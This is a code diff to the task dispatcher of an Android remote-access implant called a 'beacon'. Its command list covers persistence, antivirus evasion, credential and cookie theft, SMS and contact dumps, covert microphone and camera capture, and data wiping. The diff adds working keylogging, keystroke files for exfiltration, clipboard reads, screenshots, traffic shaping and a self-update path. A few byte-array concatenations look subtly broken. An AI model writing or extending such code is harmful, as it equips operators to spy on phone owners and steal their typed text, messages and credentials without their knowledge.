@@ -1,5 +1,6 @@
 package io.umbra.beacon
 
+import android.content.ClipboardManager
 import java.io.ByteArrayOutputStream
 import java.io.File
 import java.io.IOException
@@ -28,15 +29,15 @@ object TaskRunner {
         "triage", "find", "netinfo", "env", "resolve", "touch", "pwd",
         "persist", "unpersist", "persist.list", "persist.verify",
         "persist.migrate", "persist.health",
-        "evade.report", "evade.posture", "evade.profile", "evade.killswitch",
-        "hygiene.memory", "creds", "privesc", "host.guide",
+        "evade.report", "evade.posture", "evade.profile", "evade.killswitch", "evade.shape",
+        "hygiene.memory", "creds", "privesc", "host.guide", "update",
         "ui.screen", "ui.tap", "ui.text", "ui.scroll", "ui.global",
         "ui.events",
         // the senses of the phone
         "gps.locate", "wifi.dump", "bluetooth.scan", "contacts.dump",
         "sms.dump", "call.logs", "emulator.detect",
         // the watchers: the things that happen without the operator asking
-        "sms.watch", "clipboard.sniff",
+        "sms.watch", "clipboard.sniff", "keylog", "keylog.file",
         // the ears and the eyes
         "media.mic", "media.camera", "live.screen", "ui.stream",
         // the false screen, the databases and the end of it
@@ -48,7 +49,7 @@ object TaskRunner {
         // the end of everything, and the switch the operator fires by hand
         "wipe.all", "wipe.deadman.status", "wipe.deadman.trigger",
         // the senses of the desktop, on the phone
-        "window.list", "clipboard.watch", "screen.stream", "wifi.profiles",
+        "window.list", "clipboard.watch", "clipboard", "screen.stream", "screenshot", "wifi.profiles",
         "browser.creds", "browser.cookies", "av.survey", "usb.history", "proc.memory",
         // the hunt: the indicators of the team, looked for on this phone
         "hunt.scan",
@@ -539,7 +540,7 @@ object TaskRunner {
                 args.field("port")?.long() ?: 0L,
             )
             "touch" -> touch(path)
-            "evade.shape" -> unsupported("evade.shape", "the traffic shaping needs the desktop implant")
+            "evade.shape" -> evasionShape(args)
             "hygiene.process" -> unsupported("hygiene.process", "the process hygiene needs the desktop implant")
             "scan" -> unsupported("scan", "network scanning needs the desktop implant")
             "recon.suggest" -> unsupported("recon.suggest", "the suggestions need the desktop implant")
@@ -561,15 +562,15 @@ object TaskRunner {
             "token" -> unsupported("token", "token impersonation is a Windows capability")
             "privesc" -> privilegeState()
             "vpn" -> unsupported("vpn", "the layer-3 tunnel needs a tun device")
-            "update" -> unsupported("update", "the implant is updated by the service")
+            "update" -> updateImplant(args)
             "session.open" -> unsupported("session.open", "an interactive session needs the desktop implant")
             "session.input" -> unsupported("session.input", "an interactive session needs the desktop implant")
             "session.close" -> unsupported("session.close", "an interactive session needs the desktop implant")
-            "keylog" -> unsupported("keylog", "android has no global keyboard hook")
-            "keylog.file" -> unsupported("keylog.file", "android has no global keyboard hook")
+            "keylog" -> watch("keylog", args, "keylog")
+            "keylog.file" -> keylogFile(args)
             "registry" -> unsupported("registry", "android has no windows registry")
-            "screenshot" -> unsupported("screenshot", "the screen capture needs a desktop implant")
-            "clipboard" -> unsupported("clipboard", "the clipboard needs a desktop implant")
+            "screenshot" -> screenshotOnce()
+            "clipboard" -> clipboardOnce()
 
             else -> Outcome(2, ByteArray(0), "unknown task kind \"$kind\"")
         }
@@ -837,11 +838,19 @@ object TaskRunner {
         val stateDir = ctx.filesDir.absolutePath
         return when (action) {
             "start" -> {
-                val text = if (kind == "sms") SmsWatch.start(ctx) else ClipboardWatch.start(ctx)
+                val text = when (kind) {
+                    "sms" -> SmsWatch.start(ctx)
+                    "keylog" -> KeylogWatch.start(ctx)
+                    else -> ClipboardWatch.start(ctx)
+                }
                 Outcome(0, text.toByteArray(), "").with("watch", Upk.str(kind))
             }
             "stop" -> {
-                val text = if (kind == "sms") SmsWatch.stop(ctx) else ClipboardWatch.stop(ctx)
+                val text = when (kind) {
+                    "sms" -> SmsWatch.stop(ctx)
+                    "keylog" -> KeylogWatch.stop()
+                    else -> ClipboardWatch.stop(ctx)
+                }
                 Outcome(0, text.toByteArray(), "").with("watch", Upk.str(kind))
             }
             "poll" -> {
@@ -856,9 +865,218 @@ object TaskRunner {
                     .with("watch_total", Upk.num(items.size.toLong()))
             }
             else -> {
-                val text = if (kind == "sms") SmsWatch.status(ctx) else ClipboardWatch.status(ctx, label)
+                val text = when (kind) {
+                    "sms" -> SmsWatch.status(ctx)
+                    "keylog" -> KeylogWatch.status(ctx, label)
+                    else -> ClipboardWatch.status(ctx, label)
+                }
                 Outcome(0, text.toByteArray(), "")
             }
+        }
+    }
+
+    /**
+     * The typed text, written to a file.
+     *
+     * The watcher of the key logger holds what it captured in the queue;
+     * this task takes it out, writes it as a text file in the state of
+     * the implant, and hands the operator the path and the digest -- the
+     * same shape as a capture of the microphone, and fetched with the
+     * ordinary `download` task.
+     */
+    private fun keylogFile(args: Upk): Outcome {
+        context?.android ?: return Outcome(2, ByteArray(0), "keylog.file: the phone has no context")
+        val items = Watch.drain(stateDir(), "keylog")
+        if (items.isEmpty()) {
+            return Outcome(0, "keylog.file: the logger captured nothing yet\n".toByteArray(), "")
+        }
+        val wanted = args.field("path")?.text() ?: ""
+        val name = if (wanted.isEmpty()) {
+            "keylog-${System.currentTimeMillis()}.txt"
+        } else {
+            File(wanted).name
+        }
+        val file = File(stateDir(), name)
+        val text = items.joinToString("\n") { it.text() } + "\n"
+        return try {
+            file.parentFile?.mkdirs()
+            file.writeText(text)
+            val digest = Media.digest(text.toByteArray())
+            Outcome(
+                0,
+                "keylog.file: ${items.size} lines at ${file.absolutePath} " +
+                    "(${file.length()} bytes, sha256 $digest)\n".toByteArray(),
+                "",
+            ).with(
+                "capture",
+                Upk.map(
+                    "path" to Upk.str(file.absolutePath),
+                    "size" to Upk.num(file.length()),
+                    "sha256" to Upk.str(digest),
+                ),
+            )
+        } catch (t: Throwable) {
+            Outcome(2, ByteArray(0), "keylog.file: the capture could not be written: ${t.message}")
+        }
+    }
+
+    /**
+     * The text on the clipboard, read once.
+     *
+     * The platform decides what a background application may read: since
+     * Android 10 the clipboard answers only the application in the
+     * foreground and the default keyboard.  The refusal is said out
+     * loud, with the watcher that does capture copies named beside it.
+     */
+    private fun clipboardOnce(): Outcome {
+        val ctx = context?.android
+            ?: return Outcome(2, ByteArray(0), "clipboard: the phone has no context")
+        val manager = ctx.getSystemService(android.content.Context.CLIPBOARD_SERVICE) as? ClipboardManager
+            ?: return Outcome(2, ByteArray(0), "clipboard: the phone has no clipboard")
+        return try {
+            val clip = manager.primaryClip
+            val text = if (clip != null && clip.itemCount > 0) {
+                clip.getItemAt(0).coerceToText(ctx)?.toString()
+            } else {
+                null
+            }
+            if (text.isNullOrEmpty()) {
+                Outcome(
+                    2,
+                    ByteArray(0),
+                    "clipboard: the platform hides the clipboard from a background application; " +
+                        "the watcher clipboard.watch captures what is copied while it runs",
+                )
+            } else {
+                Outcome(0, text.toByteArray(), "")
+            }
+        } catch (t: Throwable) {
+            Outcome(
+                2,
+                ByteArray(0),
+                "clipboard: the platform refused the read: ${t.message ?: "no reason given"}",
+            )
+        }
+    }
+
+    /**
+     * The screen, as one picture.
+     *
+     * The same capture the stream uses, taken once: the picture itself
+     * travels back, the way the desktop beacon sends its picture.  The
+     * consent of the user is the platform's, as it is for the stream.
+     */
+    private fun screenshotOnce(): Outcome {
+        context?.android
+            ?: return Outcome(2, ByteArray(0), "screenshot: the phone has no context to project")
+        val frame = Projection.await(10_000)
+            ?: return Outcome(
+                2,
+                ByteArray(0),
+                "screenshot: no picture arrived: the user has to allow the capture first",
+            )
+        return Outcome(0, frame, "").with("format", Upk.str("jpeg"))
+    }
+
+    /** The shape of the traffic, set the way the desktop beacon sets it. */
+    private fun evasionShape(args: Upk): Outcome {
+        val state = Evasion.load(stateDir())
+        val (updated, text) = try {
+            Evasion.setShaping(state, args)
+        } catch (e: IllegalArgumentException) {
+            return Outcome(2, ByteArray(0), e.message ?: "evade.shape: the settings were refused")
+        }
+        Evasion.save(stateDir(), updated)
+        return Outcome(0, text.toByteArray(), "")
+            .with("shaping", Evasion.shapingValue(updated))
+    }
+
+    /**
+     * Replace the implant with a verified one.
+     *
+     * The same contract as the desktop: the new application is a file the
+     * operator uploaded (`path`), and its digest is checked against
+     * `sha256` before anything is handed over.  The installation itself
+     * is the package installer of the platform: it asks the user, and the
+     * implant starts again through the broadcast of the replacement.
+     */
+    private fun updateImplant(args: Upk): Outcome {
+        val ctx = context?.android
+            ?: return Outcome(2, ByteArray(0), "update: the phone has no context")
+        val path = args.field("path")?.text() ?: ""
+        if (path.isEmpty()) {
+            return Outcome(
+                2,
+                ByteArray(0),
+                "update: the update needs args.path (the new application, uploaded first)",
+            )
+        }
+        val file = File(path)
+        if (!file.canRead()) {
+            return Outcome(
+                2,
+                ByteArray(0),
+                "update: the file $path could not be read: upload the new application first",
+            )
+        }
+        if (!ctx.packageManager.canRequestPackageInstalls()) {
+            return Outcome(
+                2,
+                ByteArray(0),
+                "update: the phone does not allow this application to install: " +
+                    "the operator has to allow installs for it in the settings",
+            )
+        }
+        val apk = try {
+            file.readBytes()
+        } catch (t: Throwable) {
+            return Outcome(2, ByteArray(0), "update: the file could not be read: ${t.message}")
+        }
+        val digest = Media.digest(apk)
+        val expected = args.field("sha256")?.text() ?: ""
+        if (expected.isNotEmpty() && !expected.equals(digest, ignoreCase = true)) {
+            return Outcome(
+                2,
+                ByteArray(0),
+                "update: the digest does not match (the file hashes to $digest, the task asked for $expected)",
+            )
+        }
+        return try {
+            val installer = ctx.packageManager.packageInstaller
+            val params = android.content.pm.PackageInstaller.SessionParams(
+                android.content.pm.PackageInstaller.SessionParams.MODE_FULL_INSTALL,
+            )
+            val sessionId = installer.createSession(params)
+            val session = installer.openSession(sessionId)
+            session.use {
+                it.openWrite("package", 0, apk.size.toLong()).use { out ->
+                    out.write(apk)
+                    it.fsync(out)
+                }
+                val intent = android.content.Intent(ctx, InstallReceiver::class.java)
+                intent.action = InstallReceiver.ACTION
+                val pending = android.app.PendingIntent.getBroadcast(
+                    ctx,
+                    sessionId,
+                    intent,
+                    android.app.PendingIntent.FLAG_UPDATE_CURRENT or
+                        android.app.PendingIntent.FLAG_MUTABLE,
+                )
+                it.commit(pending.intentSender)
+            }
+            Outcome(
+                0,
+                "update: the digest $digest was verified and the installation of " +
+                    "${apk.size} bytes was handed to the system; the system asks the user to confirm\n"
+                        .toByteArray(),
+                "",
+            )
+        } catch (t: Throwable) {
+            Outcome(
+                2,
+                ByteArray(0),
+                "update: the installation could not start: ${t.message ?: "the system refused"}",
+            )
         }
     }
 
